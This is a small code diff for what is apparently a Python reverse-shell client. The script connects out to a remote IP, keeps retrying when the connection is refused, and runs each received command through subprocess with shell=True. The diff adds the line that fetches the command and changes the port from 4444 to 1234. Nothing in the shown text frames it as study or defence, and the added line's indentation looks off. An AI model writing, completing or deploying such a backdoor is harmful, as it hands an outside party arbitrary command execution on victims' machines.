@@ -24,6 +24,7 @@ def receive():
         
 def run():
     while True:
+            command = receive()
             process = subprocess.Popen(command, shell=True, stdout=subprocess.PIPE,
                                        stderr=subprocess.PIPE, stdin=subprocess.PIPE,
                                        universal_newlines=True)
@@ -41,5 +42,5 @@ def server(ip, port):
         except ConnectionRefusedError:
             time.sleep(5)  # Wait and retry
             
-server(remote_ip, 4444)
+server(remote_ip, 1234)
 run()
